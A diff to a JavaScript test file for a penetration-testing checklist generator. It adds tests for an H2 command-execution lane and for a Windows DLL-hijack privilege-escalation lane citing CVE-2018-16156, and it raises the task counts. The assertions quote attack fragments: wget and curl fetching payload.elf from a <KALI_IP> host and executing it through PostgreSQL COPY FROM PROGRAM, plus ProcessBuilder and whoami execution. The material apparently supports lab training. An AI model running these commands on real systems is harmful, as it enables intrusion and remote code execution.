@@ -137,8 +137,8 @@ test("parses the retained checklist edition with working and explanation parity"
     checklist.sourceDigest,
     "ecec4118a4af2cf2dc8f29b82712febe898620d82e82079be85ef91df4a5a731",
   );
-  assert.equal(checklist.tasks.length, 231);
-  assert.equal(new Set(checklist.tasks.map(({ id }) => id)).size, 231);
+  assert.equal(checklist.tasks.length, 237);
+  assert.equal(new Set(checklist.tasks.map(({ id }) => id)).size, 237);
   assert.deepEqual(
     checklist.modules.slice(0, 5).map(({ id }) => id),
     ["network", "ftp", "smb", "remote_access", "http"],
@@ -150,7 +150,7 @@ test("the provenance manifest pins the exact imported bytes", async () => {
   const manifest = JSON.parse(await readFile(manifestPath, "utf8"));
 
   assert.equal(manifest.edition, "2026-11-21.working.132");
-  assert.equal(manifest.expectedTaskCount, 231);
+  assert.equal(manifest.expectedTaskCount, 237);
   assert.equal(manifest.snapshotSha256, await sha256(sourcePath));
 });
 
@@ -206,6 +206,55 @@ test("the PostgreSQL lane keeps a clear remote-login and server-execution path",
   assert.match(execution.working, /wget -q http:\/\/<KALI_IP>:<HTTP_PORT>\/payload\.elf/);
   assert.match(execution.working, /curl -fsSL http:\/\/<KALI_IP>:<HTTP_PORT>\/payload\.elf/);
   assert.match(execution.working, /COPY pg_temp\."stage_<ID>" FROM PROGRAM '\/tmp\/owb-<ID>\.elf'/);
+});
+
+test("the H2 lane distinguishes target execution from the 45506 parser", async () => {
+  const checklist = parseChecklist(await readFile(sourcePath, "utf8"));
+  const identify = checklist.tasks.find(({ id }) => id === "H2-01");
+  const session = checklist.tasks.find(({ id }) => id === "H2-02");
+  const execution = checklist.tasks.find(({ id }) => id === "H2-03");
+  const troubleshooting = checklist.tasks.find(({ id }) => id === "H2-04");
+
+  assert.ok(identify);
+  assert.ok(session);
+  assert.ok(execution);
+  assert.ok(troubleshooting);
+  assert.match(identify.working, /H2 Console\|org\\\.h2\\\.Driver\|jdbc:h2:/);
+  assert.match(session.working, /SELECT H2VERSION\(\), CURRENT_USER/);
+  assert.match(execution.working, /new ProcessBuilder\(argv\)\.redirectErrorStream\(true\)/);
+  assert.match(execution.working, /DROP ALIAS IF EXISTS OWB_EXEC/);
+  assert.match(troubleshooting.working, /cmd\.exe \/c whoami/);
+  assert.match(troubleshooting.working, /r\.text\[:4000\]/);
+  assert.match(troubleshooting.working, /list index out of range/);
+  assert.match(troubleshooting.explanation, /Python parsing error/);
+});
+
+test("the Windows application lane maps a product to a privileged DLL consumer", async () => {
+  const checklist = parseChecklist(await readFile(sourcePath, "utf8"));
+  const inventory = checklist.tasks.find(({ id }) => id === "WIN-06");
+  const consumer = checklist.tasks.find(({ id }) => id === "WIN-17");
+  const dllLoad = checklist.tasks.find(({ id }) => id === "WPRIV-11");
+
+  assert.ok(inventory);
+  assert.ok(consumer);
+  assert.ok(dllLoad);
+  assert.match(inventory.working, /Wow6432Node/);
+  assert.match(inventory.working, /Do not query `Win32_Product`/);
+  assert.match(inventory.working, /searchsploit '<PRODUCT>' '<VERSION>'/);
+  assert.match(consumer.working, /GetEnvironmentVariable\('Path','Machine'\)/);
+  assert.match(consumer.working, /do not fuzz it/i);
+  assert.match(dllLoad.working, /objdump -p '<DLL_NAME>'/);
+  assert.match(dllLoad.working, /destination exists; stop/);
+  for (const marker of [
+    "PaperStream IP",
+    "FJTWSVIC",
+    "ChangeUninstallString",
+    "FjtwMkic_Fjicube_32",
+    "UninOldIS.dll",
+    "CVE-2018-16156",
+  ]) {
+    assert.match(dllLoad.explanation, new RegExp(marker.replace(/[.*+?^${}()|[\]\\]/g, "\\$&")));
+  }
 });
 
 test("the WordPress lane keeps WPScan enumeration, credential, and Site Editor paths", async () => {
@@ -520,10 +569,10 @@ test("generation is deterministic for identical input", async () => {
     const second = await generateSite({ sourcePath, manifestPath, outputRoot });
     const secondDigest = await digestTree(outputRoot);
 
-    assert.equal(first.taskCount, 226);
-    assert.equal(first.moduleCount, 47);
-    assert.equal(first.sourceTaskCount, 231);
-    assert.equal(first.sourceModuleCount, 48);
+    assert.equal(first.taskCount, 232);
+    assert.equal(first.moduleCount, 48);
+    assert.equal(first.sourceTaskCount, 237);
+    assert.equal(first.sourceModuleCount, 49);
     assert.deepEqual(second, first);
     assert.equal(secondDigest, firstDigest);
   } finally {
